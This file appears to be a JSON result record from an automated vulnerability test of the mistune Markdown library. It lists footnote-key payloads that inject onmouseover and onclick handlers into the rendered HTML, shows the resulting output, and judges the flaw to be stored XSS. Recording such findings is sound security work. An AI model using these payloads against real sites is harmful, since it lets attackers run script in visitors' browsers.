@@ -1,0 +1,114 @@
+{
+ "verdict": "proven",
+ "reason": "{\"text\": \"Hello[^a\\\" onmouseover=\\\"alert(1)]\\n\\n[^a\\\" onmouseover=\\\"alert(1)]: note\"} → event: onmouseover",
+ "technical": false,
+ "platform": "linux",
+ "version": "python@sha256:6d1ef73b35eb9aa9e2e268517bc82e2e8ec7a74dbac397b46c70b020331084d0",
+ "attempts": [
+  {
+   "input": {
+    "text": "Hello[^a\" onmouseover=\"alert(1)]\n\n[^a\" onmouseover=\"alert(1)]: note"
+   },
+   "signal": "event: onmouseover",
+   "denied": false,
+   "timed_out": false,
+   "output": "<p>Hello<sup class=\"footnote-ref\" id=\"fnref-a\" onmouseover=\"alert(1)\"><a href=\"#fn-a\" onmouseover=\"alert(1)\">1</a></sup></p>\n<div class=\"footnotes\">\n<hr>\n<ol><li id=\"fn-a\" onmouseover=\"alert(1)\"><p>note<a href=\"#fnref-a\" onmouseover=\"alert(1)\" class=\"footnote\">&#8617;</a></p></li>\n</ol>\n</div>\n"
+  },
+  {
+   "input": {
+    "text": "Hello[^a\" onclick=\"alert(1)\" x=\"]\n\n[^a\" onclick=\"alert(1)\" x=\"]: note"
+   },
+   "signal": "event: onclick",
+   "denied": false,
+   "timed_out": false,
+   "output": "<p>Hello<sup class=\"footnote-ref\" id=\"fnref-a\" onclick=\"alert(1)\" x=\"\"><a href=\"#fn-a\" onclick=\"alert(1)\" x=\"\">1</a></sup></p>\n<div class=\"footnotes\">\n<hr>\n<ol><li id=\"fn-a\" onclick=\"alert(1)\" x=\"\"><p>note<a href=\"#fnref-a\" onclick=\"alert(1)\" x=\"\" class=\"footnote\">&#8617;</a></p></li>\n</ol>\n</div>\n"
+  },
+  {
+   "input": {
+    "text": "Hello[^\"><script>alert(1)</script>]\n\n[^\"><script>alert(1)</script>]: note"
+   },
+   "signal": "",
+   "denied": false,
+   "timed_out": false,
+   "output": "<p>Hello<sup class=\"footnote-ref\" id=\"fnref-\"&gt;&lt;script&gt;alert(1)&lt;/script&gt;\"><a href=\"#fn-\"&gt;&lt;script&gt;alert(1)&lt;/script&gt;\">1</a></sup></p>\n<div class=\"footnotes\">\n<hr>\n<ol><li id=\"fn-\"&gt;&lt;script&gt;alert(1)&lt;/script&gt;\"><p>note<a href=\"#fnref-\"&gt;&lt;script&gt;alert(1)&"
+  },
+  {
+   "input": {
+    "text": "Hello[^a\"\nonmouseover=\"alert(1)]\n\n[^a\" onmouseover=\"alert(1)]: note"
+   },
+   "signal": "event: onmouseover",
+   "denied": false,
+   "timed_out": false,
+   "output": "<p>Hello<sup class=\"footnote-ref\" id=\"fnref-a\" onmouseover=\"alert(1)\"><a href=\"#fn-a\" onmouseover=\"alert(1)\">1</a></sup></p>\n<div class=\"footnotes\">\n<hr>\n<ol><li id=\"fn-a\" onmouseover=\"alert(1)\"><p>note<a href=\"#fnref-a\" onmouseover=\"alert(1)\" class=\"footnote\">&#8617;</a></p></li>\n</ol>\n</div>\n"
+  },
+  {
+   "input": {
+    "text": "[x][a\" onmouseover=\"alert(1)]\n\n[a\" onmouseover=\"alert(1)]: http://example.com"
+   },
+   "signal": "",
+   "denied": false,
+   "timed_out": false,
+   "output": "<p><a href=\"http://example.com\">x</a></p>\n"
+  }
+ ],
+ "cost": 0.0956114,
+ "judgements": [
+  {
+   "verdict": "violation",
+   "why": "Girdi yalnızca ham yorum metni; herhangi bir kayıtlı üye bunu gönderebilir. Test `markdown`'ı varsayılan ayarlarla çağırmış ve ek bir ayrıcalık vermemiş. Ölçülen etki, çıktıda bir `onmouseover` olay işleyicisinin oluşması. Bunun olası nedeni, dipnot anahtarının HTML özniteliğine kaçışlanmadan yazılması; kodu incelemedim, bu bir çıkarım. HTML her ziyaretçinin gördüğü sayfaya eklendiği için bu, depolanmış XSS'tir. Bağlam, üyelerin sayfaya betik veya olay işleyicisi eklemesini açıkça yasaklıyor."
+  }
+ ],
+ "history": [
+  {
+   "recipe": {
+    "claim": "A remote attacker who controls the Markdown text can inject script or HTML into the rendered page because the key produced by _keyify is not properly escaped.",
+    "platform": "any",
+    "rule": "Members may use Markdown formatting, but must not be able to add scripts or event handlers to the page.",
+    "function": {
+     "file": "mistune.py",
+     "name": "_keyify"
+    },
+    "signal": {
+     "kind": "xss",
+     "step": "sonuc"
+    },
+    "setup": [],
+    "attempt": [
+     {
+      "call": "mistune.py#markdown",
+      "args": [
+       {
+        "$input": "text"
+       }
+      ],
+      "save": "sonuc"
+     }
+    ],
+    "benign": {
+     "text": "Hello[^note]\n\n[^note]: a harmless footnote"
+    },
+    "benign_expected": "footnote-ref",
+    "attack": {
+     "text": "Hello[^a\" onmouseover=\"alert(1)]\n\n[^a\" onmouseover=\"alert(1)]: note"
+    },
+    "variants": [
+     {
+      "text": "Hello[^a\" onclick=\"alert(1)\" x=\"]\n\n[^a\" onclick=\"alert(1)\" x=\"]: note"
+     },
+     {
+      "text": "Hello[^\"><script>alert(1)</script>]\n\n[^\"><script>alert(1)</script>]: note"
+     },
+     {
+      "text": "Hello[^a\"\nonmouseover=\"alert(1)]\n\n[^a\" onmouseover=\"alert(1)]: note"
+     },
+     {
+      "text": "[x][a\" onmouseover=\"alert(1)]\n\n[a\" onmouseover=\"alert(1)]: http://example.com"
+     }
+    ],
+    "weaken": []
+   },
+   "verdict": "proven",
+   "reason": "{\"text\": \"Hello[^a\\\" onmouseover=\\\"alert(1)]\\n\\n[^a\\\" onmouseover=\\\"alert(1)]: note\"} → event: onmouseover"
+  }
+ ]
+}
